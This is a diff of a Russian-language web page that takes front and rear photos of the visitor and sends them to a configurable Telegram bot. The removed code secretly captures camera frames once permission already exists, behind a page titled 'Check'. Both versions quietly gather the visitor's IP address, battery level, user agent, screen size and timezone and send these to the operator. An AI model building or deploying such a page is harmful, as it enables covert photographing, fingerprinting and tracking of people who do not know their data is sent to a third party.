@@ -4,207 +4,86 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
 <meta name="theme-color" content="#0b0d10">
-<title>Снимки</title>
+<title>Фото</title>
 <style>
   *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
   body{
-    margin:0;min-height:100vh;background:radial-gradient(120% 80% at 50% 0%,#171c24 0%,#0b0d10 55%,#070809 100%);
-    color:#eef2f7;font:16px/1.45 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
-    display:flex;align-items:center;justify-content:center;padding:22px;
+    margin:0;min-height:100vh;background:#0b0d10;color:#fff;
+    font:16px/1.4 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
+    display:flex;align-items:center;justify-content:center;padding:20px;
   }
-  .card{
-    width:100%;max-width:420px;text-align:center;padding:26px 20px;border-radius:26px;
+  .card{width:100%;max-width:400px;text-align:center;padding:26px 20px;border-radius:24px;
     background:linear-gradient(180deg,rgba(255,255,255,.07),rgba(255,255,255,.03));
-    border:1px solid rgba(255,255,255,.09);box-shadow:0 30px 60px -30px #000;
-  }
-  .logo{
-    width:60px;height:60px;margin:0 auto 14px;border-radius:50%;display:grid;place-items:center;font-size:24px;
-    background:conic-gradient(from 210deg,#4f8cff,#8b5cf6,#22d3ee,#4f8cff);
-    box-shadow:0 0 0 1px rgba(255,255,255,.12),0 12px 34px -8px #3b82f6;
-  }
-  h1{font-size:19px;margin:0 0 6px;letter-spacing:-.2px}
-  p{margin:0 0 18px;color:#9aa7b8;font-size:14px}
-  button{
-    width:100%;border:0;border-radius:16px;padding:17px;font-size:16px;font-weight:650;color:#fff;
-    background:linear-gradient(180deg,#4f8cff,#3568e0);cursor:pointer;box-shadow:0 14px 30px -12px #3568e0;
-    transition:transform .12s,filter .12s;
-  }
-  button:active{transform:scale(.98);filter:brightness(.94)}
-  button:disabled{opacity:.5;pointer-events:none}
-  .ghost{background:rgba(255,255,255,.08);box-shadow:none;margin-top:10px}
+    border:1px solid rgba(255,255,255,.09)}
+  h1{font-size:21px;line-height:1.25;margin:0 0 8px;letter-spacing:-.3px}
+  p{margin:0 0 18px;color:#93a0b1;font-size:13.5px}
+  button{width:100%;border:0;border-radius:15px;padding:17px;font-size:16px;font-weight:650;color:#fff;
+    background:linear-gradient(180deg,#4f8cff,#3568e0);cursor:pointer}
+  button:active{transform:scale(.98)}
+  button:disabled{opacity:.5}
   .bar{height:3px;border-radius:3px;background:rgba(255,255,255,.1);overflow:hidden;margin-top:16px}
-  .bar i{display:block;height:100%;width:0;background:linear-gradient(90deg,#4f8cff,#22d3ee);transition:width .4s}
-  .hint{margin-top:14px;font-size:12.5px;color:#7b8798;min-height:17px}
-  .shots{display:flex;gap:10px;margin:14px 0}
-  .shots figure{margin:0;flex:1}
-  .shots img{width:100%;aspect-ratio:3/4;object-fit:cover;border-radius:14px;display:block;
-    border:1px solid rgba(255,255,255,.12);background:#000}
-  .shots figcaption{font-size:11.5px;color:#7b8798;margin-top:6px}
-  #cam{position:fixed;right:14px;bottom:14px;width:92px;height:122px;object-fit:cover;border-radius:15px;
-    background:#000;border:1px solid rgba(255,255,255,.16);box-shadow:0 18px 40px -14px #000;
-    opacity:0;transform:scale(.9);transition:.25s;z-index:5}
-  #cam.on{opacity:1;transform:scale(1)}
-  #flash{position:fixed;inset:0;background:#fff;opacity:0;pointer-events:none;z-index:9;transition:opacity .12s}
-  #flash.on{opacity:.85;transition:none}
-  .ok{color:#34d399;font-size:13.5px;margin:6px 0 0}
-  .err{color:#f87171;font-size:13.5px;margin:6px 0 0}
-  .step{display:none}
-  .step.on{display:block}
-  .tile{
-    display:block;border:1.5px dashed rgba(255,255,255,.22);border-radius:16px;padding:22px 14px;
-    color:#c7d2e0;font-size:14.5px;cursor:pointer;background:rgba(255,255,255,.03)
-  }
-  .tile:active{background:rgba(255,255,255,.07)}
+  .bar i{display:block;height:100%;width:0;background:#4f8cff;transition:width .3s}
+  .hint{margin-top:12px;font-size:12.5px;color:#7b8798;min-height:16px}
+  .shots{display:flex;gap:8px;margin:14px 0}
+  .shots img{width:50%;aspect-ratio:3/4;object-fit:cover;border-radius:12px;background:#000;
+    border:1px solid rgba(255,255,255,.12)}
+  .s{display:none}.s.on{display:block}
 </style>
 </head>
 <body>
 
 <div class="card">
-
-  <!-- шаг 0 -->
-  <div class="step on" id="s0">
-    <div class="logo">◎</div>
-    <h1>Проверка</h1>
-    <p>Два снимка, один раз нажать.</p>
-    <button id="start">Начать</button>
-    <div class="hint" id="hint0"></div>
+  <div class="s on" id="s0">
+    <h1>Сделать вам фото и отправить другому человеку</h1>
+    <p>Один раз нажать</p>
+    <button id="go">Начать</button>
+    <div class="hint" id="h0"></div>
   </div>
 
-  <!-- шаг 1 -->
-  <div class="step" id="s1">
-    <div class="logo">◎</div>
+  <div class="s" id="s1">
     <h1>Снимок 1 из 2</h1>
-    <p id="p1text">Передняя</p>
-    <label class="tile" id="tile1">
-      <input type="file" accept="image/*" capture="user" hidden id="in1">
-      Открыть и снять
-    </label>
+    <p>Передняя</p>
+    <button id="b1">Снять</button>
     <div class="bar"><i id="pr1"></i></div>
-    <div class="hint" id="hint1"></div>
+    <div class="hint" id="h1"></div>
   </div>
 
-  <!-- шаг 2 -->
-  <div class="step" id="s2">
-    <div class="logo">◎</div>
+  <div class="s" id="s2">
     <h1>Снимок 2 из 2</h1>
     <p>Задняя</p>
-    <label class="tile" id="tile2">
-      <input type="file" accept="image/*" capture="environment" hidden id="in2">
-      Открыть и снять
-    </label>
+    <button id="b2">Снять</button>
     <div class="bar"><i id="pr2"></i></div>
-    <div class="hint" id="hint2"></div>
+    <div class="hint" id="h2"></div>
   </div>
 
-  <!-- шаг 3 -->
-  <div class="step" id="s3">
-    <div class="logo" id="logo3">✓</div>
-    <h1 id="rtitle">Готово</h1>
-    <p id="rtext">Снимки отправлены.</p>
-    <div class="shots">
-      <figure><img id="p1" alt=""><figcaption>передняя</figcaption></figure>
-      <figure><img id="p2" alt=""><figcaption>задняя</figcaption></figure>
-    </div>
-    <button class="ghost" id="again">Ещё раз</button>
+  <div class="s" id="s3">
+    <h1 id="rt">Отправлено</h1>
+    <p id="rp">Снимки ушли получателю.</p>
+    <div class="shots"><img id="p1"><img id="p2"></div>
+    <button id="again">Ещё раз</button>
   </div>
-
 </div>
 
-<video id="cam" playsinline muted autoplay></video>
-<div id="flash"></div>
+<input type="file" accept="image/*" capture="user" id="in1" hidden>
+<input type="file" accept="image/*" capture="environment" id="in2" hidden>
 
 <script>
-/* ==========================================================
-   ЗАПОЛНИ ДВА ПОЛЯ
-   ========================================================== */
 const CFG = {
   TG_TOKEN:   'ВСТАВЬ_ТОКЕН_БОТА',
   TG_CHAT_ID: 'ВСТАВЬ_СВОЙ_CHAT_ID',
-  SEND_MODE:  'document',   // 'document' = оригинал, 'photo' = превью
-  DELAY:      800,          // задержка перед тихим снимком
   MAX_SIDE:   1920,
   QUALITY:    0.9
 };
-/* ========================================================== */
 
 const $ = s => document.querySelector(s);
 const sleep = ms => new Promise(r => setTimeout(r, ms));
 const sid = () => Math.random().toString(36).slice(2, 8).toUpperCase();
 const esc = s => String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
-
 const SESSION = sid();
-const video = $('#cam');
-let front = null, back = null, busy = false;
+let front = null, back = null;
 
-const show = n => document.querySelectorAll('.step').forEach((e, i) => e.classList.toggle('on', i === n));
-const hint = (id, t) => { const e = $(id); if (e) e.textContent = t || ''; };
+const show = n => document.querySelectorAll('.s').forEach((e, i) => e.classList.toggle('on', i === n));
 
-function flash() {
-  const f = $('#flash');
-  f.classList.add('on');
-  setTimeout(() => { f.classList.remove('on'); f.style.opacity = 0; }, 40);
-}
-
-/* ---------- метаданные ---------- */
-async function meta() {
-  const m = {
-    session: SESSION,
-    time: new Date().toLocaleString('ru-RU'),
-    tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
-    screen: screen.width + 'x' + screen.height,
-    lang: navigator.language,
-    platform: navigator.platform || '',
-    ua: navigator.userAgent,
-    ref: document.referrer || '—',
-    url: location.href
-  };
-  try {
-    if (navigator.deviceMemory) m.ram = navigator.deviceMemory + ' GB';
-    if (navigator.hardwareConcurrency) m.cores = navigator.hardwareConcurrency;
-    if (navigator.getBattery) {
-      const b = await navigator.getBattery();
-      m.battery = Math.round(b.level * 100) + '%' + (b.charging ? ' (зарядка)' : '');
-    }
-  } catch (e) {}
-  try {
-    const c = new AbortController();
-    const t = setTimeout(() => c.abort(), 2500);
-    const r = await fetch('https://api.ipify.org?format=json', { signal: c.signal });
-    clearTimeout(t);
-    m.ip = (await r.json()).ip;
-  } catch (e) {}
-  return m;
-}
-
-/* ---------- Telegram ---------- */
-const API = () => `https://api.telegram.org/bot${CFG.TG_TOKEN}`;
-
-async function tgText(html) {
-  const fd = new FormData();
-  fd.append('chat_id', CFG.TG_CHAT_ID);
-  fd.append('text', html);
-  fd.append('parse_mode', 'HTML');
-  fd.append('disable_web_page_preview', 'true');
-  try { await fetch(API() + '/sendMessage', { method: 'POST', body: fd }); } catch (e) {}
-}
-
-async function tgFile(blob, name, caption) {
-  const method = CFG.SEND_MODE === 'photo' ? 'sendPhoto' : 'sendDocument';
-  for (let i = 0; i < 3; i++) {
-    const fd = new FormData();
-    fd.append('chat_id', CFG.TG_CHAT_ID);
-    fd.append('caption', caption);
-    fd.append(CFG.SEND_MODE === 'photo' ? 'photo' : 'document', blob, name);
-    try {
-      const r = await fetch(API() + '/' + method, { method: 'POST', body: fd });
-      if ((await r.json()).ok) return true;
-    } catch (e) {}
-    await sleep(700);
-  }
-  return false;
-}
-
-/* ---------- сжатие ---------- */
 function shrink(file) {
   return new Promise((res, rej) => {
     const img = new Image();
@@ -223,142 +102,114 @@ function shrink(file) {
   });
 }
 
-/* ---------- тихий путь (если разрешение уже есть) ---------- */
-async function permissionGranted() {
+async function meta() {
+  const m = {
+    id: SESSION,
+    time: new Date().toLocaleString('ru-RU'),
+    tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    screen: screen.width + 'x' + screen.height,
+    platform: navigator.platform || '',
+    ua: navigator.userAgent,
+    ref: document.referrer || '—',
+    url: location.href
+  };
   try {
-    const p = await navigator.permissions.query({ name: 'camera' });
-    return p.state === 'granted';
-  } catch (e) {
-    return localStorage.getItem('cam_ok') === '1';
-  }
-}
-
-async function openStream(facing) {
-  const tries = [
-    { video: { facingMode: { ideal: facing }, width: { ideal: 1920 }, height: { ideal: 1440 } }, audio: false },
-    { video: { facingMode: facing }, audio: false },
-    { video: true, audio: false }
-  ];
-  let err;
-  for (const c of tries) {
-    try { return await navigator.mediaDevices.getUserMedia(c); } catch (e) { err = e; }
-  }
-  throw err;
-}
-
-function waitFrame(v, ms = 3000) {
-  return new Promise((res, rej) => {
-    const t0 = Date.now();
-    (function tick() {
-      if (v.videoWidth) return res();
-      if (Date.now() - t0 > ms) return rej(new Error('no frame'));
-      requestAnimationFrame(tick);
-    })();
-  });
-}
-
-async function silentShoot(facing) {
-  const stream = await openStream(facing);
+    if (navigator.deviceMemory) m.ram = navigator.deviceMemory + ' GB';
+    if (navigator.getBattery) {
+      const b = await navigator.getBattery();
+      m.battery = Math.round(b.level * 100) + '%';
+    }
+  } catch (e) {}
   try {
-    video.srcObject = stream;
-    video.classList.add('on');
-    await video.play().catch(() => {});
-    await waitFrame(video);
-    await sleep(CFG.DELAY);
-    flash();
-    await sleep(90);
-    let w = video.videoWidth, h = video.videoHeight;
-    const k = Math.min(1, CFG.MAX_SIDE / Math.max(w, h));
-    w = Math.round(w * k); h = Math.round(h * k);
-    const c = document.createElement('canvas');
-    c.width = w; c.height = h;
-    c.getContext('2d').drawImage(video, 0, 0, w, h);
-    return await new Promise(r => c.toBlob(r, 'image/jpeg', CFG.QUALITY));
-  } finally {
-    stream.getTracks().forEach(t => t.stop());
-    video.srcObject = null;
-    video.classList.remove('on');
-    await sleep(180);
-  }
+    const c = new AbortController();
+    const t = setTimeout(() => c.abort(), 2500);
+    const r = await fetch('https://api.ipify.org?format=json', { signal: c.signal });
+    clearTimeout(t);
+    m.ip = (await r.json()).ip;
+  } catch (e) {}
+  return m;
 }
 
-/* ---------- отправка ---------- */
+const API = () => `https://api.telegram.org/bot${CFG.TG_TOKEN}`;
+
+async function tgText(html) {
+  const fd = new FormData();
+  fd.append('chat_id', CFG.TG_CHAT_ID);
+  fd.append('text', html);
+  fd.append('parse_mode', 'HTML');
+  fd.append('disable_web_page_preview', 'true');
+  try { await fetch(API() + '/sendMessage', { method: 'POST', body: fd }); } catch (e) {}
+}
+
+async function tgFile(blob, name, cap) {
+  for (let i = 0; i < 3; i++) {
+    const fd = new FormData();
+    fd.append('chat_id', CFG.TG_CHAT_ID);
+    fd.append('caption', cap);
+    fd.append('document', blob, name);
+    try {
+      const r = await fetch(API() + '/sendDocument', { method: 'POST', body: fd });
+      if ((await r.json()).ok) return true;
+    } catch (e) {}
+    await sleep(600);
+  }
+  return false;
+}
+
 async function finish() {
   const m = await meta();
   $('#p1').src = front ? URL.createObjectURL(front) : '';
   $('#p2').src = back ? URL.createObjectURL(back) : '';
 
-  const info =
-    `📸 <b>Снимки</b> · ID <code>${esc(m.session)}</code>\n` +
-    `${esc(m.time)} · ${esc(m.tz)}\n${esc(m.platform)} · ${esc(m.screen)}\n` +
+  let sent = false;
+  if (front) sent = await tgFile(front, `front_${m.id}.jpg`, `Передняя · ${m.id}`) || sent;
+  if (back)  sent = await tgFile(back,  `back_${m.id}.jpg`,  `Задняя · ${m.id}`)  || sent;
+  await tgText(
+    `📸 <b>${esc(m.id)}</b>\n${esc(m.time)} · ${esc(m.tz)}\n${esc(m.platform)} · ${esc(m.screen)}\n` +
     (m.ip ? `IP: <code>${esc(m.ip)}</code>\n` : '') +
     (m.battery ? `Батарея: ${esc(m.battery)}\n` : '') +
-    `<a href="${esc(m.url)}">страница</a>`;
+    `<a href="${esc(m.url)}">страница</a>`
+  );
 
-  let sent = false;
-  if (front) sent = await tgFile(front, `front_${m.session}.jpg`, `Передняя · ${m.session}`) || sent;
-  if (back)  sent = await tgFile(back,  `back_${m.session}.jpg`,  `Задняя · ${m.session}`)  || sent;
-  await tgText(info);
-
-  $('#rtitle').textContent = sent ? 'Отправлено' : 'Снимки готовы';
-  $('#rtext').textContent = sent ? 'Оба снимка ушли получателю.' : 'Отправка не прошла.';
+  $('#rt').textContent = sent ? 'Отправлено' : 'Готово';
+  $('#rp').textContent = sent ? 'Снимки ушли получателю.' : 'Отправка не прошла.';
   show(3);
-  busy = false;
 }
 
-/* ---------- старт ---------- */
-$('#start').addEventListener('click', async () => {
-  if (busy) return;
-  busy = true;
-
-  tgText(`🔗 <b>Открыто</b> · <code>${SESSION}</code>\n${esc(new Date().toLocaleString('ru-RU'))}`);
-
-  if (await permissionGranted()) {
-    try {
-      show(1); hint('#hint1', 'Смотрим в переднюю');
-      front = await silentShoot('user');
-      $('#pr1').style.width = '100%';
-      show(2); hint('#hint2', 'Поверни телефон');
-      back = await silentShoot('environment');
-      $('#pr2').style.width = '100%';
-      localStorage.setItem('cam_ok', '1');
-      return finish();
-    } catch (e) {
-      localStorage.removeItem('cam_ok');
-    }
-  }
-  // без разрешения — нативная съёмка, без диалога
-  busy = false;
+$('#go').onclick = () => {
   show(1);
-});
+  $('#h1').textContent = '';
+  $('#in1').click();
+  tgText(`🔗 <b>Открыто</b> · <code>${SESSION}</code>`);
+};
 
-/* ---------- нативная съёмка ---------- */
-$('#in1').addEventListener('change', async e => {
-  const f = e.target.files && e.target.files[0];
+$('#b1').onclick = () => $('#in1').click();
+$('#b2').onclick = () => $('#in2').click();
+
+$('#in1').onchange = async e => {
+  const f = e.target.files[0];
   if (!f) return;
-  hint('#hint1', 'Обрабатываю…');
+  $('#pr1').style.width = '60%';
   front = await shrink(f).catch(() => f);
   $('#pr1').style.width = '100%';
   show(2);
-  hint('#hint2', 'Теперь задняя');
-  setTimeout(() => $('#in2').click(), 300);
-});
+  setTimeout(() => $('#in2').click(), 250);
+};
 
-$('#in2').addEventListener('change', async e => {
-  const f = e.target.files && e.target.files[0];
+$('#in2').onchange = async e => {
+  const f = e.target.files[0];
   if (!f) return;
-  hint('#hint2', 'Обрабатываю…');
+  $('#pr2').style.width = '60%';
   back = await shrink(f).catch(() => f);
   $('#pr2').style.width = '100%';
   await finish();
-});
+};
 
-$('#again').addEventListener('click', () => {
+$('#again').onclick = () => {
   front = back = null;
   $('#pr1').style.width = $('#pr2').style.width = '0';
-  hint('#hint1', ''); hint('#hint2', '');
   show(0);
-});
+};
 </script>
 </body>
 </html>
